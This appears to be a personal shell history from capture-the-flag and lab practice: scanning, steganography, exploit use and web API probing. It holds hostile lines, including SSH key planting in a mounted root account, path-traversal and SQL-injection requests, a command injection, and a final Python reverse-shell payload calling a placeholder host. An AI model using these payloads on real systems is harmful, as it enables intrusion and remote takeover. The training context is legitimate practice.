+  285  sudo cat ~/.ssh/id_rsa.pub >> /tmp/r00t/root/.ssh/authorized_keys
+  286  man chmod
+  287  sudo chmod -R a+w /tmp/r00t/root
+  288  sudo cat ~/.ssh/id_rsa.pub >> /tmp/r00t/root/.ssh/authorized_keys
+  289  umount /tmp/r00t 
+  290  sudo umount /tmp/r00t 
+  291  ssh root@192.168.56.3
+  292  man ssh
+  293  ssh -c rsa root@192.168.56.3
+  294  man ssh
+  295  ssh -i ~/.ssh/id_rsa root@192.168.56.3
+  296  man ssh
+  297  ssh -i ~/.ssh/id_rsa -Z -v  root@192.168.56.3
+  298  ls ./.ssh
+  299  ssh -i ~/.ssh/ -Z -v  root@192.168.56.3
+  300  ssh -i ~/.ssh/id_rsa_pub -Z -v  root@192.168.56.3
+  301  who
+  302  ssh -i ~/.ssh/id_rsa_pub  root@192.168.56.3
+  303  ssh -i ~/.ssh/id_rsa.pub  root@192.168.56.3
+  304  ssh -i ~/.ssh/id_rsa.pub  -v root@192.168.56.3
+  305  man ssh
+  306  man 8 ssd
+  307  man 8 sshd
+  308  man ssh-keygen
+  309  ssh -i ~/.ssh/id_rsa  -v -o HostKeyAlogrithms=+ssh_rsa root@192.168.56.3
+  310  ssh -i ~/.ssh/id_rsa  -v -o HostKeyAlogrithms=+ssh-rsa root@192.168.56.3
+  311  ssh -G dummyhost
+  312  ssh -G dummyhost | grep rsa
+  313  sudo sshd -t
+  314  ssh -i ~/.ssh/id_rsa  -v -o HostKeyAlgorithms=+ssh-rsa root@192.168.56.3
+  315  ssh  -v -o HostKeyAlgorithms=+ssh-rsa root@192.168.56.3
+  316  ssh  -v -o HostKeyAlgorithms=+ssh-rsa msfadmin@192.168.56.3
+  317  who
+  318  whoami
+  319  users
+  320  groups
+  321  cat ~/.ssh/ssh_config
+  322  ls ./.ssh
+  323  ls /etc/ssh/
+  324  cat /etc/ssh/ssh_config
+  325  cp /etc/ssh/ssh_config ~/.ssh/config
+  326  ls ./.ssh
+  327  vim ./.ssh/config
+  328  ssh -v  msfadmin@192.168.56.3
+  329  man 
+  330  man ssh-keygen
+  331  ssh-keygen -f 192.168.56.3
+  332  man ssh-keygen
+  333  ssh-keygen -F 192.168.56.3
+  334  cat ~/.ssh/known_hosts
+  335  cat ~/.ssh/known_hosts
+  336  ssh-keygen -lv -f ~/.ssh/known_hosts
+  337  ls -l ~/.ssh/id_rsa
+  338  whoami
+  339  exir
+  340  exit
+  341  ls
+  342  uname -a
+  343  exit
+  344  msfconsole
+  345  ip addr
+  346  ip addr --help
+  347  ip addr help
+  348  ping 192.168.56.3
+  349  ping google.com
+  350  telnet 192.168.56.3
+  351  telnet 192.168.56.3 6200
+  352  telnet 192.168.56.3 21
+  353  telnet 192.168.56.3 6200
+  354  whoami
+  355  uname -a
+  356  telnet 192.168.56.3 6200
+  357  telnet 192.168.56.3 21
+  358  telnet 192.168.56.3 6200
+  359  telnet 192.168.56.3 1524
+  360  telnet 192.168.56.3 1525
+  361  telnet 192.168.56.3 1523
+  362  telnet 192.168.56.3 1524
+  363  ls
+  364  cat nine_exploits_distcc
+  365  mv nine_exploits_distcc nine_exploits_distcc.rc
+  366  vim nine_exploits_distcc.rc
+  367  sudo ss -lptn 'sport = :4444'
+  368  sudo kill -9 40583
+  369  vim nine_exploits_distcc.rc
+  370  smbclient -L //192.168.56.3
+  371  msfconsole
+  372  smbclient  //192.168.56.3/tmp
+  373  sudo ss -lptn 'sport = :4444'
+  374  man ss
+  375  sudo ss -lptn 'sport = :4444'
+  376  ps aux
+  377  ps aux | grep msfconsole
+  378  sudo ss
+  379  sudo ss -l
+  380  man ss
+  381  man ip
+  382  l;s
+  383  wget https://challenge-files.cylabacademy.net/library/bf6ce90b17a773e3381a0b32b3bc624a0c8818e09346f5cee59e9fc66088934a/network-dump.flag.pcap
+  384  ping google.com
+  385  ip addr
+  386  ip eth0 down
+  387  ip help
+  388  ifconfig eth1 up
+  389  ifconfig help
+  390  ifconfig -h
+  391  sudo ifconfig eth1 up
+  392  ping google.com
+  393  wget https://challenge-files.cylabacademy.net/library/bf6ce90b17a773e3381a0b32b3bc624a0c8818e09346f5cee59e9fc66088934a/network-dump.flag.pcap
+  394  file network-dump.flag.pcap
+  395  open wireshark
+  396  ^[[200~'s'9EpP@@
+  397  python
+  398  la
+  399  wget https://challenge-files.cylabacademy.net/library/883849551666a765cd24608e055e165493c49b8e0e07289c311a5fe231a63f36/shark1.pcapng
+  400  file shark1.pcapng
+  401  wget https://challenge-files.cylabacademy.net/library/c867f9c01ef11f33b38ca48b413b5b9b3067891682c49225c0cc97c32bcb4082/tftp.pcapng
+  402  file tftp.pcapng
+  403  exiftool tftp.pcapng
+  404  strings tftp.pcapng
+  405  strings tftp.pcapng -n 7 | grep academy
+  406  cd picoCFT
+  407  ls
+  408  file plan
+  409  cat plan
+  410  file picture1.bmp
+  411  file picture2.bmp
+  412  file picture3.bmp
+  413  file program.deb
+  414  strings -n 7 program.deb
+  415  ./program.deb
+  416  sudo ./program.deb
+  417  cat program.deb
+  418  binwalk program.deb
+  419  binwalk -Me program.deb
+  420  cd /home/kali/picoCFT/_program.deb.extracted/_5A2.extracted/usr/share/doc/steghide/
+  421  ls
+  422  gzip -u README.gz
+  423  gzip --help
+  424  gzip -d README.gz
+  425  ls
+  426  cat README | less
+  427  cat TODO
+  428  steghide
+  429  cd -
+  430  ls
+  431  exiftool picture*.bmp
+  432  apropos steg
+  433  apropos steg*
+  434  strings -n 7 picture1.bmp | grep academy
+  435  strings -n 7 picture2.bmp | grep academy
+  436  strings -n 7 picture3.bmp | grep academy
+  437  strings -n 7 picture3.bmp
+  438  zsteg 
+  439  steghide 
+  440  apt install zsteg
+  441  sudo apt install zsteg
+  442  apt search zsteg
+  443  sudo apt update
+  444  sudo apt install zsteg
+  445  sudo apt search zsteg
+  446  steghide --help
+  447  steghide extract -sf picture1.bmp
+  448  cat plan
+  449  ls
+  450  cd -
+  451  ls
+  452  ls -r
+  453  ls -F
+  454  ls -R
+  455  file BUGS
+  456  cat BUGS
+  457  file copyright
+  458  cat copyright
+  459  cat CREDITS
+  460  cat HISTORY
+  461  steghide --help
+  462  ls
+  463  cat README
+  464  binwalk --help
+  465  cd -
+  466  ls
+  467  binwalk -Mek -C binwalk_extraction -f binwalk_output.txt
+  468  ls
+  469  cat binwalk_output.txt
+  470  ls -l
+  471  rm -rf binwalk_extraction
+  472  binwalk -Mek -C binwalk_extraction -f binwalk_output.txt > output.txt
+  473  cat output.txt
+  474  rm -rf binwalk_extraction
+  475  binwalk -Mek -C binwalk_extraction
+  476  binwalk -Mek -C binwalk_extraction -f binwalk_output.txt program.deb
+  477  cat binwalk_output.txt
+  478  cd /home/kali/picoCFT/binwalk_extraction/_program.deb.extracted/_84.extracted
+  479  ls
+  480  file control
+  481  cat control
+  482  cat md5sums
+  483  cd -
+  484  cat binwalk_output.txt
+  485  ls /home/kali/picoCFT/binwalk_extraction/_program.deb.extracted/_5A2.extracted/usr/share/doc/steghide/_LEAME.gz.extracted
+  486  cd /home/kali/picoCFT/binwalk_extraction/_program.deb.extracted/_5A2.extracted/usr/share/doc/steghide/_LEAME.gz.extracted
+  487  file 0
+  488  cat 0
+  489  cd -
+  490  ls
+  491  cat plan
+  492  cat picture1.bmp
+  493  ls
+  494  reset
+  495  ls
+  496  cd ..
+  497  ls
+  498  ls vm_shared
+  499  cp ~/picoCTF/picture*.bmp ~/vm_shared
+  500  cp ~/picoCFT/picture*.bmp ~/vm_shared
+  501  cd pic
+  502  cd picoCFT
+  503  strings -n 7 picture1.bmp | grep password | passphrase
+  504  strings -n 7 picture1.bmp | grep "password|passphrase"
+  505  strings -n 7 picture1.bmp | grep passphrase
+  506  strings -n 8 picture1.bmp
+  507  strings -n 8 picture1.bmp | grep -e passphrase
+  508  strings -n 8 picture1.bmp | grep -e password
+  509  strings -n 8 picture1.bmp | grep pass
+  510  gem
+  511  gem help commands
+  512  gem search zsteg
+  513  sudo gem install zsteg
+  514  zsteg --version
+  515  zsteg
+  516  zsteg -a picture1.bmp
+  517  zsteg -a picture2.bmp
+  518  zsteg -a picture3.bmp
+  519  zsteg --help
+  520  zsteg -a --extract 'b7p,b,lsb,Yx,prime' picture3.bmp
+  521  zsteg -a --extract 'b7p,b,lsb,Yx,prime' picture3.bmp > my_exec_file
+  522  file my_exec_file
+  523  sh ./my_exec_file
+  524  xxd --help
+  525  xxd my_exec_file
+  526  unzip picture1.bmp
+  527  unzip picture2.bmp
+  528  steghide --help
+  529  steghide extract -sf picture1.bmp -p password
+  530  steghide extract -sf picture1.bmp -p diligence
+  531  steghide extract -sf picture1.bmp -p ""
+  532  steghide extract -sf picture1.bmp -p passphrase
+  533  steghide extract -sf picture1.bmp -p tftprocks
+  534  steghide extract -sf picture1.bmp -p tftprocks!
+  535  steghide extract -sf picture1.bmp -p academy
+  536  steghide extract -sf picture1.bmp -p steghide
+  537  la
+  538  cd picoCFT
+  539  ls
+  540  steghide extract -sf picture1.bmp -p DUEDILIGENCE
+  541  steghide extract -sf picture1.bmp -p duediligence
+  542  steghide extract -sf picture1.bmp -p DUEDILIGENCE
+  543  steghide extract -sf picture2.bmp -p DUEDILIGENCE
+  544  steghide extract -sf picture3.bmp -p DUEDILIGENCE
+  545  ls
+  546  cat flag.txt
+  547  ping [REDACTED_IP]
+  548  nmap -sC -sV -p 8080 [REDACTED_IP]
+  549  nmap -sC -sV -p- [REDACTED_IP]
+  550  smbclient  -N -L //[REDACTED_IP]
+  551  smbclient  -N -L //[REDACTED_IP]/users
+  552  smbclient  -N -L -U bob //[REDACTED_IP]/users
+  553  smbclient  -U bob //[REDACTED_IP]/users
+  554  ls
+  555  cat flag.txt
+  556  whatweb
+  557  eyewitness
+  558  whatweb -l
+  559  whatweb -l | less
+  560  whatweb --info-plugins Zoom
+  561  clear
+  562  ffuf
+  563  apropos SecWord
+  564  ls /usr/share/bin/
+  565  ls /usr/share/bin
+  566  ls /usr/bin/
+  567  ls /usr/share/
+  568  ls /usr/share/ | grep SecList
+  569  ls /usr/share/ | grep -i SecList
+  570  ls /usr/share/ | grep -i Sec
+  571  ls /usr/share/
+  572  clear
+  573  sudo apt -y install seclists
+  574  apropos SecLists
+  575  ls /usr/share/
+  576  whereis seclists
+  577  ls /usr/bin
+  578  ls /usr/bin/seclists/
+  579  ls /usr/bin/seclists
+  580  file /usr/bin/seclists
+  581  ls /usr/share/seclists
+  582  cat /etc/resolve.conf
+  583  touch /etc/resolve.conf
+  584  sudo touch /etc/resolve.conf
+  585  vim  /etc/resolve.conf
+  586  sudo vim  /etc/resolve.conf
+  587  ping 154.57.164.83
+  588  nmap -sC -sV -p32600 154.57.164.83
+  589  gobuster dir -u 154.57.164.83 -w /usr/share/seclists/Discovery/Web-Content/common.txt
+  590  gobuster dir -u http://154.57.164.83:32600 -w /usr/share/seclists/Discovery/Web-Content/common.txt
+  591  gobuster dns -u http://154.57.164.83:32600 -w /usr/share/seclists/Discovery/Web-Content/common.txt
+  592  gobuster dns -d http://154.57.164.83:32600 -w /usr/share/seclists/Discovery/Web-Content/common.txt
+  593  curl -IL 154.57.164.83:32600
+  594  whatweb 154.57.164.83:32600
+  595  openvpn academy-regular.ovpn
+  596  ping google.com
+  597  sudo openvpn academy-regular.ovpn
+  598  exit
+  599  ssh bandit0@bandit.labs.overthewire.org:2220
+  600  ssh --help
+  601  ssh bandit0@bandit.labs.overthewire.org -p 2220
+  602  ssh bandit1@bandit.labs.overthewire.org -p 2220
+  603  ssh bandit2@bandit.labs.overthewire.org -p 2220
+  604  ssh bandit3@bandit.labs.overthewire.org -p 2220
+  605  ssh bandit4@bandit.labs.overthewire.org -p 2220
+  606  shutdown now
+  607  ssh bandit0@bandit.labs.overthewire.org:2220
+  608  ssh --help
+  609  ssh bandit0@bandit.labs.overthewire.org -p 2220
+  610  ssh bandit1@bandit.labs.overthewire.org -p 2220
+  611  ssh bandit2@bandit.labs.overthewire.org -p 2220
+  612  ssh bandit3@bandit.labs.overthewire.org -p 2220
+  613  ssh bandit4@bandit.labs.overthewire.org -p 2220
+  614  shutdown now
+  615  msfconsole
+  616  nmap -sC -sV -p 40436  154.57.164.67
+  617  searchsploit apache httpd 2.4.41
+  618  searchsploit apache
+  619  searchsploit apache httpd
+  620  searchsploit --help
+  621  searchsploit -x 50383
+  622  ls
+  623  mkdir htb
+  624  cd htb
+  625  mkdir intro; cd intro
+  626  searchsploit -m 50383
+  627  ls -l 50383.sh
+  628  vim 50383.sh
+  629  bash ./50383.sh
+  630  gobuster  -n http://154.57.164.67:40436 -w /usr/share/seclists/Discovery/Web-Content/common.txt
+  631  gobuster  dir http://154.57.164.67:40436 -w /usr/share/seclists/Discovery/Web-Content/common.txt
+  632  gobuster  dir -url http://154.57.164.67:40436 -w /usr/share/seclists/Discovery/Web-Content/common.txt
+  633  wget http://154.57.164.67:40436/index.php
+  634  cat index.php
+  635  ip addr
+  636  nmap -sC -sV 154.57.164.67
+  637  searchsploit apache httpd
+  638  searchsploit apache 2.4.41
+  639  searchsploit wordpress
+  640  searchsploit apache mod_rewrite
+  641  searchsploit -x multiple/webapps/47689.md
+  642  searchsploit wordpress 5.6.1
+  643  searchsploit simple backup
+  644  searchsploit -x php/webapps/51937.txt
+  645  searchsploit -m php/webapps/51937.txt
+  646  ls
+  647  file 51937.txt
+  648  python 51937.txt
+  649  python 51937.txt 154.57.164.66:38600 flag.txt 5
+  650  python 51937.txt http://154.57.164.66:38600/wp-admin flag.txt 5
+  651  cat simplebackup_flag.txt
+  652  curl -vi https://http://154.57.164.66:38600/wp-admin/tools.php
+  653  curl -vi https://154.57.164.66:38600/wp-admin/tools.php
+  654  curl -vi http://154.57.164.66:38600/wp-admin/tools.php
+  655  ls
+  656  wget http://154.57.164.66:38600/flag.txt
+  657  curl -vi http://154.57.164.66:38600/wp-admin/tools.php?page=backup_manager&download_backup_file=../flag.txt
+  658  wget  http://154.57.164.66:38600/wp-admin/tools.php?page=backup_manager&download_backup_file=../flag.txt
+  659  ls
+  660  cat wget-log
+  661  cat 'tools.php?page=backup_manager'
+  662  curl -vi http://154.57.164.66:38600/wp-admin/tools.php?page=backup_manager&download_backup_file=../../flag.txt
+  663  curl -vi http://154.57.164.66:38600/wp-admin/tools.php?page=backup_manager&download_backup_file=../../../flag.txt
+  664  curl -vi http://154.57.164.66:38600/wp-admin/tools.php?page=backup_manager&download_backup_file=../../../../flag.txt
+  665  curl -vi http://154.57.164.66:38600/wp-admin/tools.php?page=backup_manager&download_backup_file=../../../../../flag.txt
+  666  curl -vi http://154.57.164.66:38600/wp-admin/tools.php?page=backup_manager&download_backup_file=flag.txt
+  667  curl -vi http://154.57.164.66:38600/wp-admin/tools.php?page=backup_manager&download_backup_file=../flag.txt
+  668  curl -vi 'http://154.57.164.66:38600/wp-admin/tools.php?page=backup_manager&download_backup_file=../flag.txt'
+  669  curl -vi 'http://154.57.164.66:38600/wp-admin/tools.php?page=backup_manager&download_backup_file=../../flag.txt'
+  670  curl -vi 'http://154.57.164.66:38600/wp-admin/tools.php?page=backup_manager&download_backup_file=../../../flag.txt'
+  671  curl -vi 'http://154.57.164.66:38600/wp-admin/tools.php?page=backup_manager&download_backup_file=../../../../flag.txt'
+  672  clear
+  673  ssh user1@154.57.164.69:34137 -p password1
+  674  ssh user1@154.57.164.69 -p 34137
+  675  ssh user1@154.57.164.72 -p 33457
+  676  ssh root@154.57.164.72 -p 33457
+  677  ssh user2@154.57.164.72 -p 33457
+  678  ssh user1@154.57.164.72 -p 33457
+  679  ssh user1@154.57.164.71 -p 36260
+  680  unix-privesc-check --help
+  681  unix-privesc-check standard
+  682  msfconsole
+  683  sudo apt update && sudo apt install metasploit-framework
+  684  msfconsole
+  685  nc -lvnp 9443
+  686  jobs
+  687  fg
+  688  nc -lvnp 9443
+  689  ps aux | grep nc
+  690  jobs
+  691  nc -lvnp 9443
+  692  nc
+  693  nc [REDACTED_IP]
+  694  nc [REDACTED_IP] 80
+  695  nc -lvnp 9443
+  696  ./linpeas.sh
+  697  ./linpeas.sh --help
+  698  ./linpeas.sh -i 154.57.164.69 -p 34137
+  699  nmap -sC -sV -p 34137  154.57.164.69
+  700  ./linpeas.sh -i 154.57.164.69 -p 34137 -a
+  701  ./linpeas.sh -i 154.57.164.69 -p 34137 -taq
+  702  ./linpeas.sh -taq
+  703  clear
+  704  cd ~/htb
+  705  ls
+  706  cd intro
+  707  ssh-keygen -h
+  708  ssh-keygen --help
+  709  ssh-keygen -f ./key
+  710  ls
+  711  cat key.pub
+  712  vim id_rsa
+  713  cat id_rsa
+  714  wc id_rsa
+  715  ssh -i id_rsa root@154.57.164.71 -p 36260
+  716  chmod 600 id_rsa
+  717  ssh -i id_rsa root@154.57.164.71 -p 36260
+  718  pwd
+  719  ls
+  720  vim image.php
+  721  apropos LinEnum
+  722  wget https://raw.githubusercontent.com/rebootuser/LinEnum/master/LinEnum.sh
+  723  cat Liq
+  724  cat LinEnum.sh
+  725  history
+  726  sudo python3 SimpleHttpServer 8080
+  727  sudo python3 -m SimpleHttpServer 8080
+  728  sudo python3 -m http.server 8080
+  729  cd htb/intro
+  730  ls
+  731  sudo python3 -m http.server 8080
+  732  jobs
+  733  history
+  734  sudo openvpn '/home/kali/vm_shared/us-east-1-ksngstr-regular.ovpn' 
+  735  clear
+  736  curl -i -X POST http://[REDACTED_IP]:31337 \\n-H "Content-Type: application\json" \\n-d '{"score": 100, "sig": "ec8425c96f613570d7bdc5c513c6e579ee707a187adaf7826c33f237dbebccc9"\n}' 
+  737  curl -i -X POST http://[REDACTED_IP]:31337/api/score \\n-H "Content-Type: application\json" \\n-d '{"score": 100, "sig": "ec8425c96f613570d7bdc5c513c6e579ee707a187adaf7826c33f237dbebccc9"\n}' 
+  738  curl -i -X GET http://[REDACTED_IP]:31337/vault \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ"
+  739  cd thm
+  740  ls
+  741  less vault.js
+  742  wget http://[REDACTED_IP]:31337/static/style.css\n
+  743  cat style.css
+  744  curl -i -X GET http://[REDACTED_IP]:31337/vault \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=sheriff_office"
+  745  curl -i -X GET http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=sheriff_office"
+  746  curl -i -X POST http://[REDACTED_IP]:31337/vault \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=sheriff_office"
+  747  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=sheriff_office"
+  748  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_cafe"
+  749  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_hotel"
+  750  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_office"
+  751  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_sheriff"
+  752  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_hashley"
+  753  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_yeti"
+  754  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_square"
+  755  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household="
+  756  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=give_me_the_flag"
+  757  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_flag"
+  758  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_inn_flag"
+  759  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_hrabour"
+  760  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_harbour"
+  761  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_harbor"
+  762  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=household"
+  763  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=household_inn"
+  764  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=cypher_stream"
+  765  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=cypherstream_inn"
+  766  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=cyphercreek_inn"
+  767  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=cyphercreek_sheriff"
+  768  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=' or 1=1'"
+  769  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=household_name"
+  770  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=household_yeti"
+  771  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=yeti_house"
+  772  telnet [REDACTED_IP]
+  773  ftp [REDACTED_IP]
+  774  ls
+  775  cat flag.txt
+  776  mv flag.txt ./htb
+  777  ftp [REDACTED_IP]
+  778  ftp -?
+  779  ftp -a [REDACTED_IP]
+  780  smbclient --help
+  781  smbclient -L //[REDACTED_IP]
+  782  smbclient -L //[REDACTED_IP]/Workshares
+  783  smbclient -N //[REDACTED_IP]/Workshares
+  784  ls
+  785  cat worknotes.txt
+  786  cat flag.txt
+  787  redis
+  788  apropos redis
+  789  ping [REDACTED_IP]
+  790  ls
+  791  mv flag.txt worknotes.txt ./htb
+  792  ls
+  793  cd htb
+  794  ls
+  795  mkdir starting_point
+  796  mv flag.txt worknotes.txt ./starting_point
+  797  ls
+  798  nmap --help
+  799  sudo apt update && sudo apt install redis-cli
+  800  apropos redis
+  801  redis-cli
+  802  redis-cli [REDACTED_IP]
+  803  redis-cli --help
+  804  redis-cli -h [REDACTED_IP]
+  805  apropos lnav
+  806  lnav
+  807  lnav --help
+  808  lnav
+  809  lnav -N
+  810  apropos logwatch
+  811  sleuthkit
+  812  fls
+  813  nmap -sC -sV [REDACTED_IP]
+  814  nmap -sC -sV [REDACTED_IP]
+  815  ping [REDACTED_IP]
+  816  ip addr
+  817  ip -4 a show tun0
+  818  ping [REDACTED_IP]
+  819  nmap -sC -sV [REDACTED_IP]
+  820  ip -4 a show tun0
+  821  ping [REDACTED_IP]
+  822  ping [REDACTED_IP]
+  823  ip -4 a 
+  824  ping google.com
+  825  ifconfig -h
+  826  ifconfig
+  827  ifconfig eth0 down
+  828  sudo ifconfig eth0 down
+  829  ifconfig
+  830  sudo ifconfig eth0 up
+  831  ifconfig
+  832  ping [REDACTED_IP]
+  833  nmap -sC -sV [REDACTED_IP]
+  834  nmap -sC -sV [REDACTED_IP]
+  835  nmap -sC -sV [REDACTED_IP]
+  836  nmap -sC -sV [REDACTED_IP]
+  837  nmap -sC -sV -p 0-65535 [REDACTED_IP]
+  838  sudo openvpn '/home/kali/vm_shared/machines_us-5.ovpn' 
+  839  sudo openvpn '/home/kali/vm_shared/machines_us-1.ovpn'
+  840  sudo openvpn '/home/kali/vm_shared/starting_points_us-starting-point-1-dhcp.ovpn'
+  841  ip addr
+  842  sudo openvpn '/home/kali/vm_shared/us-east-1-ksngstr-regular.ovpn'
+  843  nc -lvnp 8888
+  844  sudo usermod -aG vboxsf $USER
+  845  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axTw-A.HnHh-hVqlLj7e8ADqFYlnZwQjzQ" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_inn;id"
+  846  history
+  847  curl -i -X POST http://[REDACTED_IP]:31337 \\n-H "Content-Type: application\json" \\n-d '{"score": 100, "sig": "ec8425c96f613570d7bdc5c513c6e579ee707a187adaf7826c33f237dbebccc9"\n}' 
+  848  curl -i -X POST http://[REDACTED_IP]:31337/api/score \\n-H "Content-Type: application\json" \\n-d '{"score": 100, "sig": "ec8425c96f613570d7bdc5c513c6e579ee707a187adaf7826c33f237dbebccc9"\n}' 
+  849  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n-b "session=eyJ3b24iOnRydWV9.axXyLw.ArvcZZISDu9j_VJ33dxgy6FRwqc" \\n-H "Content-Type: application/x-www-form-urlencoded" \\n--data-urlencode "household=creekside_inn;id"
+  850  ping [REDACTED_IP]
+  851  curl -i -X POST http://[REDACTED_IP]:31337/api/recover \\n  -b "session=eyJ3b24iOnRydWV9.axXyLw.ArvcZZISDu9j_VJ33dxgy6FRwqc" \\n  -H "Content-Type: application/x-www-form-urlencoded" \\n  --data-urlencode 'household=creekside_inn;python3 -c '\''import socket,subprocess,os;s=socket.socket();s.connect(("YOUR_VPN_IP",4444));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];subprocess.call(["/bin/sh","-i"])'\'''
